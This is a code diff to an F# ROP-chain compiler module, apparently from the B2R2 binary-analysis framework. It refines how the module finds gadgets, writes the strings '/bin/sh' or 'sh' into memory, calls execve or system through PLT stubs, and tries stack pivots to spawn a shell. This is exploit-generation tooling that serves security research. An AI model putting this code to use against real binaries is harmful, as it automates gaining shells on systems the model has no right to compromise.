@@ -63,7 +63,8 @@ module ROPHandle =
                              (fun _ -> Summary.summary rop.LiftingUnit gadget))
       |> Ok
     with
-    | B2R2.BinIR.InvalidExprException as e -> Error <| sprintf "%A" e
+    | B2R2.BinIR.InvalidExprException
+    | UnsummarizableGadgetException as e -> Error <| e.ToString()
     | _ -> reraise ()
 
   let private getSetterMap rop =
@@ -101,10 +102,13 @@ module ROPHandle =
         []
     getSubset 1 (Set.toList set)
 
+  (* A setter is remembered with the registers set before it, which it must
+     leave alone. *)
   let private getRegsSetters setterMap regs =
-    let cache = ConcurrentDictionary<Set<string>, Option<_>>()
+    let cache = ConcurrentDictionary<Set<string> * Set<string>, Option<_>>()
     let getSetter todoSet doneSet =
-      cache.GetOrAdd(todoSet, (fun k -> findSetter setterMap todoSet doneSet))
+      let key = todoSet, doneSet
+      cache.GetOrAdd(key, (fun _ -> findSetter setterMap todoSet doneSet))
     let rec finder todoSet doneSet =
       if todoSet = Set.empty then
         Some(ROPPayload.empty, Map.empty)
@@ -143,14 +147,15 @@ module ROPHandle =
     let setterMap = getSetterMap rop
     let setableRegs = Map.fold (fun acc k _ -> acc + k) Set.empty setterMap
     let rec chainSetter = function
-      | (writer, (eip, ((aReg, aOff), (vReg, vOff)))) :: remain ->
-        match getRegsSetters setterMap (Set.ofList [ aReg; vReg ]) with
+      | (writer, (eip, w)) :: remain ->
+        let regs = Set.ofList [ w.AddrReg; w.ValueReg ]
+        match getRegsSetters setterMap regs with
         | Some(setter, regMap) ->
           (fun addr value ->
            setter
            |> setVals regMap
-               (Map.ofList [ aReg, ROPExpr.subNum32 addr aOff
-                             vReg, ROPExpr.subNum32 value vOff ])
+               (Map.ofList [ w.AddrReg, ROPExpr.subNum32 addr w.AddrOff
+                             w.ValueReg, ROPExpr.subNum32 value w.ValueOff ])
            |> ROPPayload.addGadget writer
            |> ROPPayload.addDummy32 eip) |> Some
         | None ->
@@ -194,20 +199,29 @@ module ROPHandle =
   let private memoryMappedRegions rop perm =
     BinFileOps.getMemoryMappedRegionsByPermission (getFileInfo rop) perm
 
+  (* Only the bytes the file holds are read: a segment can run past them, as
+     into .bss, whose bytes are all zero before the program starts. *)
   let private findBytes rop bytes =
     let chooser (vmRange: AddrRange) =
-      let min = vmRange.Min
-      let size = vmRange.Max - vmRange.Min + 1UL
-      rop.BinHdl.ReadBytes(min, int size)
-      |> ByteArray.tryFindIdx min bytes
+      let ptr = rop.BinHdl.File.GetBoundedPointer vmRange.Min
+      if ptr.CanReadFileBytes then
+        rop.BinHdl.ReadBytes(ptr, ptr.ReadableAmount)
+        |> ByteArray.tryFindIdx vmRange.Min bytes
+      else
+        None
     memoryMappedRegions rop Permission.Readable
     |> Seq.tryPick chooser
 
-  let private getWritableAddr rop =
-    let vmRange =
-      memoryMappedRegions rop Permission.Writable
-      |> Array.maxBy (fun range -> range.Max - range.Min + 1UL)
-    vmRange.Min + rop.BinBase
+  (* A chain holds the addresses of the binary loaded at its base. *)
+  let private rebase rop (addr: Addr) = addr + rop.BinBase
+
+  let private tryGetWritableAddr rop =
+    match memoryMappedRegions rop Permission.Writable with
+    | [||] ->
+      None
+    | ranges ->
+      let vmRange = ranges |> Array.maxBy (fun r -> r.Max - r.Min + 1UL)
+      Some(rebase rop vmRange.Min)
 
   let private toUInt32Arr (src: byte[]) =
     let srcLen = Array.length src
@@ -216,18 +230,27 @@ module ROPHandle =
     Buffer.BlockCopy(src, 0, dst, 0, srcLen)
     dst
 
+  let private writeStr rop bytes addr =
+    toUInt32Arr bytes
+    |> Array.map ROPExpr.ofUInt32
+    |> write32s rop (ROPExpr.ofUInt32 addr)
+    |> Option.map (fun payload -> Some payload, addr)
+
+  (* A string is looked for and written with the NUL that ends it, or "sh"
+     would be found in "shift". *)
   let private getOrWriteStr rop str =
-    let bytes = String.toAsciiBytes str
+    let bytes = Array.append (String.toAsciiBytes str) [| 0uy |]
     match findBytes rop bytes with
-    | None ->
-      let addr = getWritableAddr rop
-      let payload =
-        toUInt32Arr bytes
-        |> Array.map ROPExpr.ofUInt32
-        |> write32s rop (ROPExpr.ofUInt32 addr)
-      if Option.isSome payload then Some(payload, addr) else None
-    | Some addr ->
-      Some(None, addr)
+    | None -> tryGetWritableAddr rop |> Option.bind (writeStr rop bytes)
+    | Some addr -> Some(None, rebase rop addr)
+
+  (* An import is called through its PLT entry, as its table slot holds the
+     address of the import rather than code. *)
+  let private tryFindStub rop name =
+    BinFileOps.getImports rop.LiftingUnit.File
+    |> Seq.tryPick (fun entry ->
+      if entry.Name = name then entry.TrampolineAddress else None)
+    |> Option.map (rebase rop)
 
   let private getSysCall rop =
     GadgetArr.tryFind (getSummary rop >> Summary.isSysCall) rop.Gadgets
@@ -248,8 +271,8 @@ module ROPHandle =
       None
 
   let private doSysCall rop name num args =
-    match tryFindPlt rop name with
-    | Some entry -> funCall rop (ROPExpr.ofUInt32 entry.TableAddress) args
+    match tryFindStub rop name with
+    | Some stub -> funCall rop (ROPExpr.ofUInt32 stub) args
     | None -> trySysCall rop num args
 
   let sysOpen rop fname opt = doSysCall rop "open" 0x05u [| fname; opt |]
@@ -261,20 +284,28 @@ module ROPHandle =
   let sysExecve rop fname args env =
     doSysCall rop "execve" 0x0bu [| fname; args; env |]
 
+  (* A string the binary lacks is written before the call that takes it. The
+     call is what starts the shell, so without one the write is no chain. *)
+  let private prependStringWrite strWrite call =
+    match strWrite, call with
+    | Some w, Some c -> ROPPayload.merge w c |> Some
+    | None, _ -> call
+    | Some _, None -> None
+
   let private shellWithExecve rop =
     match getOrWriteStr rop "/bin/sh" with
     | Some(p1, shAddr) ->
       sysExecve rop (ROPExpr.ofUInt32 shAddr) ROPExpr.zero32 ROPExpr.zero32
-      |> ROPPayload.mergeAny p1
+      |> prependStringWrite p1
     | None ->
       None
 
   let private shellWithSystem rop =
-    match tryFindPlt rop "system", getOrWriteStr rop "sh" with
-    | Some e, Some(p1, shAddr) ->
+    match tryFindStub rop "system", getOrWriteStr rop "sh" with
+    | Some stub, Some(p1, shAddr) ->
       [| ROPExpr.ofUInt32 shAddr |]
-      |> funCall rop (ROPExpr.ofUInt32 e.TableAddress)
-      |> ROPPayload.mergeAny p1
+      |> funCall rop (ROPExpr.ofUInt32 stub)
+      |> prependStringWrite p1
     | _, _ ->
       None
 
@@ -309,7 +340,7 @@ module ROPHandle =
           |> ROPPayload.addGadget pivotor
           |> ROPPayload.merge setter |> Some
         | None ->
-          None
+          chain remain
       | [] ->
         None
     GadgetArr.pickAll (getSummary rop >> Summary.isStackPivotor setableRegs)
